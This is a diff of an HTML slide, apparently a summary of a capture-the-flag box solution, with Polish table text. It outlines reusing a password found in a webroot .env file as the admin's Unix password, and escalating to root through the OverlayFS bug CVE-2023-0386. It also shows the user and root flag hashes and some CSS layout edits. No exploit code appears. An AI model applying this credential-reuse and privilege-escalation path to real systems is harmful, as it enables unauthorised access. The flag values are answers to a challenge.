+    <tr><td class="green">user flag</td><td>/home tylko admin, .env w webroocie</td><td>hasło z .env == hasło unixowe admina</td><td class="dim">2 pliki</td></tr>
+    <tr><td class="green">root</td><td>mail + kernel 5.15.70, SUID/caps/cron czyste</td><td><span class="amber">CVE-2023-0386</span> OverlayFS</td><td class="dim">1 binarka</td></tr>
+    </tbody>
   </table>
 
   <div class="flags">
     <span>user <span class="green">aecfed32bbb3055fdbf97ef0d6bf39ba</span></span>
     <span>root <span class="red">3dd24e3bae4fa0c0244e61feae6516be</span></span>
   </div>
+  </div>
 </div>
 
 <style scoped>
-.ledger { height: 100%; box-sizing: border-box; padding: 72px 80px; display: flex; flex-direction: column; justify-content: center; }
-.ltitle { font-size: 44px; margin-bottom: 36px; }
+.ledger { position: absolute; inset: 0; box-sizing: border-box; padding: 56px 80px; display: flex; flex-direction: column; justify-content: center; }
+.ltitle { font-size: 44px; margin-bottom: 32px; padding-bottom: 18px; border-bottom: 2px solid var(--grid); }
 .flags { margin-top: 44px; display: flex; gap: 64px; font-size: 24px; color: var(--dim); }
 .flags .green, .flags .red { font-weight: 700; }
 </style>
